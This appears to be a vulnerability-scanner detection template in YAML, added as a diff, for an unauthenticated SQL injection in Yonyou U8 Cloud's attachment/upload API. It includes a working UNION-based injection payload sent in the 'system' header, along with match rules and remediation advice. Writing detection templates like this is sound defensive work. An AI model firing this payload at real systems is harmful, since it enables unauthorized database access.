@@ -1,0 +1,68 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-yonyou-u8cloud-upload-sqli
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /u8cloud/api/hr/attachment/upload?mssql_error
+    Headers: "Content-Type: application/json\ntrantype: pk\nisEncrypt: N\nsign: token\nsystem: 1' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,CHAR(113)+CHAR(106)+CHAR(120)+CHAR(112)+CHAR(113)+ISNULL(CAST(111*111 AS VARCHAR(4000)),CHAR(32))+CHAR(113)+CHAR(120)+CHAR(113)+CHAR(120)+CHAR(113),NULL-- QIwq"
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 'system 请求头注入 union select 12321，报错信息回显计算结果'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      12321
+      errorcode
+    Logic: ''
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      ORA-
+      errorcode
+    Logic: 'or'
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '9.8'
+Fingerprint: '用友'
+Lang: [java]
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友 U8 Cloud attachment/upload SQL 注入（system 头回显）
+    Description: |
+      用友 U8 Cloud /u8cloud/api/hr/attachment/upload 接口将 system 请求头内容拼入 SQL，未认证攻击者可通过 union 注入使报错信息回显任意计算结果。
+      判定依据：注入 111*111，响应同时包含 12321 与 errorcode（SQL Server），或包含 ORA- 与 errorcode（Oracle 报错链），二者任一命中即证明注入生效。
+      已知边界：仅覆盖该注入点位；WAF 拦截 system 头或统一错误处理时漏报。
+    Solution: |
+      升级用友官方补丁；对 system 头做白名单校验并参数化查询。
+    AffectedProducts: 用友 U8 Cloud
+  en:
+    Name: Yonyou U8 Cloud attachment/upload SQL Injection (system header)
+    Description: |
+      The system header of /u8cloud/api/hr/attachment/upload in Yonyou U8 Cloud is concatenated into SQL; unauthenticated union injection echoes computed results through error messages.
+      Detection: 111*111 must surface as 12321 together with errorcode (SQL Server), or ORA- with errorcode (Oracle chain); either hit proves injection.
+      Limits: this vector only; WAF-filtered system headers or unified error handling cause misses.
+    Solution: |
+      Apply Yonyou patch; whitelist the system header; parameterize queries.
+    AffectedProducts: Yonyou U8 Cloud
